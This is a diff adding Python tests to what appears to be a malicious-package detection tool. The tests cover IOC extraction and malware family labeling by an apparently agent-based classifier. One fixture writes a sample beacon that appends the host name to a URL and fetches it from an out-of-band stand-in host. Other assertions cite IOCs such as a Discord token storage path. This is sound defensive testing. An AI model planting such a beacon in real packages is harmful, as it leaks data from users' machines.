@@ -932,3 +932,29 @@ def test_ioc_problem_rejects_code_snippets():
     assert ioc_problem("path", "C:\\Users\\Public\\a.exe") is None
     assert ioc_problem("path", "~/.config/discord/Local Storage") is None
     assert ioc_problem("url", "http://x.oast.fun/?a=1&b=2") is None
+
+
+def test_read_metadata_lists_code_iocs(tmp_path):
+    root = tmp_path / "uus-912.6"
+    root.mkdir()
+    (root / "setup.py").write_text("from setuptools import setup\nsetup(name='uus', url='https://github.com/x/y')\n")
+    (root / "main.py").write_text("BASE = 'http://abc.oast-cn.byted-dast.example'\n# docs https://pypi.org/project/x\n"
+                                  "full_url = BASE + '/?h=' + host\nurllib.request.urlopen(full_url)\n")
+    out = metadata.run({"path": str(root)})
+    vals = {(i["type"], i["value"], i["file"], i["line"]) for i in out["iocs_in_code"]}
+    assert ("url", "http://abc.oast-cn.byted-dast.example", "main.py", 1) in vals
+    assert not any("github.com" in v[1] or "pypi.org" in v[1] for v in vals)   # URL phổ biến bị bỏ
+    assert list(out)[:3] == ["name", "version", "iocs_in_code"]                 # nằm đầu, không bị cắt
+
+
+def test_family_name_not_behavior_label_or_mal_id():
+    base = {"verdict": {"label": "malicious", "confidence": "high"}}
+    r = ReactAgent.finalize({**base, "family": {"name": "stealer", "behavior_type": "stealer", "sources": ["OSV"]}},
+                            set(), {})
+    assert r["family"]["name"] == "" and r["family"]["behavior_type"] == "stealer"
+    r = ReactAgent.finalize({**base, "family": {"name": "MAL-2025-48898", "behavior_type": "other", "sources": ["OSV"]}},
+                            set(), {})
+    assert r["family"]["name"] == "" and r["family"]["sources"] == ["OSV", "MAL-2025-48898"]
+    r = ReactAgent.finalize({**base, "family": {"name": "byted_dast", "behavior_type": "dependency_confusion_beacon"}},
+                            set(), {})
+    assert r["family"]["name"] == "byted_dast"
